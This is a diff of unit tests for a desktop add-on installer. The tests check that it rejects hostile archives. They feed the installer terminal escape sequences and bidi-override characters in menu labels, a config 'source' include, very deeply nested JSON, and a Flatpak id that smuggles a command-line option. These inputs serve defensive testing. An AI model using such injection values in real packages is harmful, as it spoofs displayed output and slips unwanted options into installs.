+        long = b"".join(b"bind = SUPER, %d, exec, true\n" % i for i in range(kit.MAX_SHOWN_LINES + 1))
+        out = self.install(self.esc2("esc2c", hypr=long), "--allow-code")
+        self.assertIn(f"hypr.conf has {kit.MAX_SHOWN_LINES + 1} lines; Core shows every line of an add-on "
+                      f"from an archive and refuses files over {kit.MAX_SHOWN_LINES}", out)
+        self.nothing_installed()
+
+    def test_sa_included_files_are_refused(self):
+        out = self.install(self.esc2("src", hypr=b"source = ~/.config/hypr/other.conf\n"), "--allow-code")
+        self.assertIn("source", out)
+        self.assertIn("hypr.conf", out)
+        self.nothing_installed()
+
+    # ── S-B: menu.json from an archive ──
+    def test_sb_menu_json_needs_its_own_section_and_clean_labels(self):
+        mj = json.dumps({"sections": [{"id": "system", "label": "Sys\u001b[2K\u001b[1A", "items": [
+            {"id": "u", "label": "Update everything\u001b[1A\u001b[2K", "kind": "run",
+             "cmd": "exec prime-core run pm start"}]}]}).encode()
+        path = mk(self.home / "pm.tar.gz", [("pm/portable.json", json.dumps(manifest("pm")).encode(), 0o644),
+                                            ("pm/menu.json", mj, 0o644)])
+        out = self.install(path, "--allow-code")
+        self.assertClean(out)
+        self.assertIn('menu.json sections[0]: "id" must be the add-on\'s name (pm), so it can\'t add rows to '
+                      "Prime's own menu sections", out)
+        self.assertIn("menu.json sections[0].label: one line of printable text", out)
+        self.assertIn("menu.json sections[0].items[0].label: one line of printable text", out)
+        self.nothing_installed()
+        good = {"sections": [{"id": "pmok", "label": "Mine", "items": [
+            {"id": "u", "label": "Start it", "kind": "run", "cmd": "exec prime-core run pmok start"}]}]}
+        path = mk(self.home / "pmok.tar.gz", [("pmok/portable.json", json.dumps(manifest("pmok")).encode(), 0o644),
+                                              ("pmok/menu.json", json.dumps(good, indent=7).encode(), 0o644)])
+        out = self.install(path, ok=True)
+        self.assertIn(kit.TIER_LINES[1], out)
+        self.assertIn("menu.json — Prime Desktop menu rows that run this add-on's own actions", out)
+        kept = (self.personal / "pmok/menu.json").read_text()
+        self.assertEqual(kept, kit.portable_menu_json(good, "pmok"), "Core writes its own copy")
+        # any other field or command makes the menu code: shown in full, and it needs --allow-code
+        good["sections"][0]["items"][0]["extra"] = "kept"
+        path = mk(self.home / "pmx.tar.gz", [("pmx/portable.json", json.dumps(manifest("pmx")).encode(), 0o644),
+                                             ("pmx/menu.json", json.dumps(good).replace("pmok", "pmx").encode(), 0o644)])
+        out = self.install(path)
+        self.assertIn(kit.TIER_LINES[3], out)
+        self.assertIn("| sections[0].items[0].extra: kept", out)
+        self.assertIn("run again with --allow-code", out)
+
+    def test_sb_prime_addon_prints_local_strings_clean(self):
+        folder = self.personal / "loc"
+        folder.mkdir(parents=True)
+        (folder / "portable.json").write_text(json.dumps(manifest("loc", title="Loc")))
+        (folder / "menu.json").write_text(json.dumps({"sections": [{"id": "loc", "label": "L\u001b[2K", "items": [
+            {"id": "u", "label": "Up\u001b[1A\u0085\u202e", "kind": "run", "cmd": "true"}]}]}))
+        (folder / "addon.conf").write_bytes(b"TITLE='Loc\x1b[2K'\nDESCRIPTION='d\x07'\nBINDS='SUPER, X, exec, a\x1b[1Ab'\n")
+        for verb in (("info", "loc"), ("list",)):
+            with self.subTest(verb=verb):
+                result = subprocess.run([str(ADDON), *verb], env=self.env, capture_output=True, text=True, timeout=60)
+                self.assertClean(result.stdout + result.stderr)
+                self.assertNotIn("\u202e", result.stdout)
+                self.assertNotIn("\u0085", result.stdout)
+
+    # ── NICE ──
+    def test_nice_deep_json_and_flatpak_ids(self):
+        out = self.install(mk(self.home / "deep.tar.gz", [("deep/portable.json", b"[" * 100000, 0o644)]))
+        self.assertIn("is nested too deeply to read", out)
+        self.assertNotIn("Traceback", out)
+        out = self.install(mk(self.home / "deep2.tar.gz", [
+            ("deep2/portable.json", json.dumps(manifest("deep2")).encode(), 0o644),
+            ("deep2/menu.json", b"[" * 100000, 0o644)]))
+        self.assertIn("menu.json is nested too deeply", out)
+        self.assertNotIn("Traceback", out)
+        out = self.install(mk(self.home / "fp.tar.gz", [
+            ("fp/portable.json", json.dumps(manifest("fp")).encode(), 0o644),
+            ("fp/addon.conf", b'TITLE="Nice Tool"\nDESCRIPTION="A nice tool"\nFLATPAKS="--user.a.b org.x.Y"\n', 0o644)]),
+            "--allow-code")
+        self.assertIn("FLATPAKS has Flathub ids that aren't valid: --user.a.b", out)
+        self.nothing_installed()
+        self.assertIsNone(kit.FLATPAK.fullmatch("-x.a.b"))
+        self.assertIsNotNone(kit.FLATPAK.fullmatch("org.x.Y"))
 
 
 class Archives(Sandbox):
@@ -1238,7 +1625,7 @@ class Archives(Sandbox):
         preview = self.cli("remove-core", "--preview", program=alone)
         self.assertIn(f"Would remove {unpacked}", preview)
         self.assertIn("prime-addon-ow--menu-start.desktop", preview)
-        self.cli("remove-core", program=alone)
+        self.cli("remove-core", "--yes", program=alone)
         self.assertFalse(unpacked.exists())
         self.assertEqual(self.marked(), [], "no menu entry is left pointing at the removed Core")
         self.assertEqual(list((self.home / ".local/state/prime").glob("addon-integrations/*")), [])
